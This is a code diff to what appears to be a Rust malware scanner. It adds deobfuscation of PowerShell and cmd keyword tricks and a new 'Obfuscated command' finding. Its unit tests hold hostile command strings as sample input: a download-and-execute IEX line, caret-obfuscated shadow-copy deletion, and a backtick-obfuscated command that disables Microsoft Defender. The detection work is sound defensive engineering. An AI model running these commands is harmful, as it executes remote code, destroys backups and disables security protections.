@@ -48,6 +48,18 @@ fn text(data: &[u8]) -> String {
     data.iter().filter(|&&b| b != 0).map(|&b| (b as char).to_ascii_lowercase()).collect()
 }
 
+/// Undoes the cheap tricks that break up keywords: PowerShell backticks (Do`wnl`oad), cmd carets (p^ower^shell)
+/// and string concatenation ('Down'+'loadString', "Down" + "loadString").
+fn deobfuscate(t: &str) -> String {
+    let mut out = t.replace(['`', '^'], "");
+    for q in ['\'', '"'] {
+        for glue in ["+", " +", "+ ", " + "] {
+            out = out.replace(&format!("{q}{glue}{q}"), "");
+        }
+    }
+    out
+}
+
 /// PowerShell payloads hidden as base64: `-enc <b64>`, `-e <b64>`, `-encodedcommand <b64>`, FromBase64String('<b64>').
 fn decoded_payloads(original: &[u8]) -> Vec<String> {
     let raw: String = original.iter().filter(|&&b| b != 0).map(|&b| b as char).collect(); // base64 is case-sensitive
@@ -81,10 +93,14 @@ fn near(t: &str, needles: &[&str]) -> bool {
 
 /// Findings for a script's content: "Script: <rule>" (threat) or "Suspicious script: <rule>".
 pub fn check(data: &[u8]) -> Vec<String> {
-    let mut texts = vec![text(data)];
+    let plain = text(data);
+    let mut texts = vec![plain.clone()];
     let decoded = decoded_payloads(data);
     let encoded = !decoded.is_empty();
     texts.extend(decoded);
+    let clear: Vec<String> = texts.iter().map(|t| deobfuscate(t)).filter(|c| !texts.contains(c)).collect();
+    let obfuscated = !clear.is_empty();
+    texts.extend(clear);
     let mut hits: Vec<String> = vec![];
     for t in &texts {
         for (name, threat, needles) in RULES {
@@ -98,6 +114,10 @@ pub fn check(data: &[u8]) -> Vec<String> {
     }
     if encoded {
         hits.push("Suspicious script: Encoded PowerShell command".into());
+    }
+    // a rule that only matches after undoing the tricks means someone hid it on purpose
+    if obfuscated && !hits.is_empty() && RULES.iter().all(|(_, _, n)| !near(&plain, n)) && !encoded {
+        hits.push("Suspicious script: Obfuscated command".into());
     }
     hits
 }
@@ -120,6 +140,17 @@ mod tests {
         assert_eq!(check(b"IEX (New-Object Net.WebClient).DownloadString('http://x/a')"), ["Script: Downloads and runs code"]);
         assert!(check(b"Write-Host 'hello'; Get-ChildItem").is_empty());
         assert!(check(b"@echo off\r\ncopy a b\r\n").is_empty());
+    }
+
+    #[test]
+    fn obfuscation_undone() {
+        assert_eq!(check(b"IEX (New-Object Net.WebClient).('Down'+'loadString')('http://x')"),
+                   ["Script: Downloads and runs code", "Suspicious script: Obfuscated command"]);
+        assert_eq!(check(b"v^s^s^a^d^m^i^n delete shadows /all"),
+                   ["Script: Deletes shadow copies (ransomware)", "Suspicious script: Obfuscated command"]);
+        assert_eq!(check(b"Set-MpPref`erence -Disable`RealtimeMonitoring 1"),
+                   ["Script: Turns off Microsoft Defender", "Suspicious script: Obfuscated command"]);
+        assert!(check(b"$a = 'x' + 'y'; Write-Host $a").is_empty());
     }
 
     #[test]
